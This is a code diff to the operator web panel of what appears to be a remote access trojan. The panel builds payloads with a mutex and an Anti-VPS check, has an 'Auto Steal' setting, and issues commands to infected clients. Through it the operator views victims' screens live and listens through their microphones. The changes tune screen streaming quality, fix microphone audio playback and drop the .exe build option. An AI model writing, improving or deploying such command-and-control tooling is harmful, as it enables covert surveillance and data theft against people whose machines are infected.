@@ -215,7 +215,7 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
         <label>Mutex: <input id="b_mutex" value="KARAR_TEMP"></label>
         <label>Комментарий: <input id="b_comment" value="comment"></label>
         <label><input type="checkbox" id="b_antivps"> Anti-VPS</label>
-        <label>Расширение: <select id="b_ext"><option value="py">.py</option><option value="exe">.exe</option></select></label>
+        <label>Расширение: <select id="b_ext"><option value="py">.py</option></select></label>
       </fieldset>
       <fieldset style="flex:1; min-width:240px;"><legend>Поведение</legend>
         <label>Auto Steal: <select><option>Once</option></select></label>
@@ -642,17 +642,17 @@ function handleBin(ab){
 
   if (head.indexOf('SCREEN:') === 0) {
     var blob = new Blob([ab.slice(7)], {type:'image/jpeg'});
-    var canvas = $('screenCanvas');
+    var canvasEl = $('screenCanvas');
     var img = $('screenImg');
 
     if (window.createImageBitmap) {
       createImageBitmap(blob).then(function(bmp){
-        if (!canvas) return;
-        if (canvas.width !== bmp.width) { canvas.width = bmp.width; canvas.height = bmp.height; }
-        var cctx = canvas.getContext('2d');
+        if (!canvasEl) return;
+        if (canvasEl.width !== bmp.width) { canvasEl.width = bmp.width; canvasEl.height = bmp.height; }
+        var cctx = canvasEl.getContext('2d');
         cctx.drawImage(bmp, 0, 0);
         bmp.close();
-        canvas.style.display = 'block';
+        canvasEl.style.display = 'block';
         if (img) img.style.display = 'none';
         var ns = $('noSignal'); if (ns) ns.style.display = 'none';
       }).catch(function(){});
@@ -661,7 +661,7 @@ function handleBin(ab){
         if (img.src && img.src.indexOf('blob:') === 0) URL.revokeObjectURL(img.src);
         img.src = URL.createObjectURL(blob);
         img.style.display = 'block';
-        if (canvas) canvas.style.display = 'none';
+        if (canvasEl) canvasEl.style.display = 'none';
       }
       var ns = $('noSignal'); if (ns) ns.style.display = 'none';
     }
@@ -689,10 +689,11 @@ function handleBin(ab){
   if (head.indexOf('MIC:') === 0 && isMicPlaying && audioCtx) {
     try {
       var i16 = new Int16Array(ab.slice(4));
+      if (i16.length === 0) return;
       var f32 = new Float32Array(i16.length);
       for (var j = 0; j < i16.length; j++) f32[j] = i16[j] / 32768.0;
 
-      var buf = audioCtx.createBuffer(1, f32.length, 48000);
+      var buf = audioCtx.createBuffer(1, f32.length, 44100);
       buf.getChannelData(0).set(f32);
       var src = audioCtx.createBufferSource();
       src.buffer = buf;
@@ -778,7 +779,7 @@ window.toggleCam = function(btn) {
 
 window.startStream = function(){
   if (!currentClient) return;
-  wsSend({ action:'command', client_id:currentClient, cmd:'stream 12 40 800' });
+  wsSend({ action:'command', client_id:currentClient, cmd:'stream 15 75 1280' });
 };
 window.stopStream = function(){
   if (!currentClient) return;
@@ -788,8 +789,9 @@ window.toggleMic = function(btn){
   if (!requireClient()) return;
   if (!audioCtx) {
     try {
-      audioCtx = new (window.AudioContext || window.webkitAudioContext)({ latencyHint: 'interactive' });
-    } catch(e){ return; }
+      audioCtx = new (window.AudioContext || window.webkitAudioContext)({ latencyHint: 'interactive', sampleRate: 44100 });
+      console.log('[MIC] AudioContext sampleRate =', audioCtx.sampleRate);
+    } catch(e){ console.error('AudioContext error', e); return; }
   }
   if (isMicPlaying) {
     isMicPlaying = false;
@@ -802,6 +804,7 @@ window.toggleMic = function(btn){
     window.__micNextTime = 0;
     wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
     if (btn) { btn.classList.add('active'); btn.innerText = '🎤 Микрофон ВКЛ'; }
+    console.log('[MIC] started, waiting for chunks...');
   }
 };
 
@@ -891,11 +894,11 @@ window.selectClient = function(id, name){
   setText('comp_target', name || id);
   var img = $('screenImg');
   if (img) { img.src = ''; img.style.display = 'none'; }
-  var canvas = $('screenCanvas');
-  if (canvas) {
-    var cctx = canvas.getContext('2d');
-    cctx.clearRect(0, 0, canvas.width, canvas.height);
-    canvas.style.display = 'none';
+  var canvasEl = $('screenCanvas');
+  if (canvasEl) {
+    var cctx = canvasEl.getContext('2d');
+    cctx.clearRect(0, 0, canvasEl.width, canvasEl.height);
+    canvasEl.style.display = 'none';
   }
   var ns = $('noSignal');
   if (ns) {
@@ -939,7 +942,7 @@ window.createBuild = function(){
     .then(function(blob){
       var url = URL.createObjectURL(blob);
       var a = document.createElement('a');
-      a.href = url; a.download = name + (ext === 'exe' ? '.exe' : '.py');
+      a.href = url; a.download = name + '.py';
       document.body.appendChild(a); a.click(); a.remove();
       setTimeout(function(){ URL.revokeObjectURL(url); }, 1000);
       if (st) { st.style.color = 'var(--green)'; st.innerText = '✅ Файл собран'; }
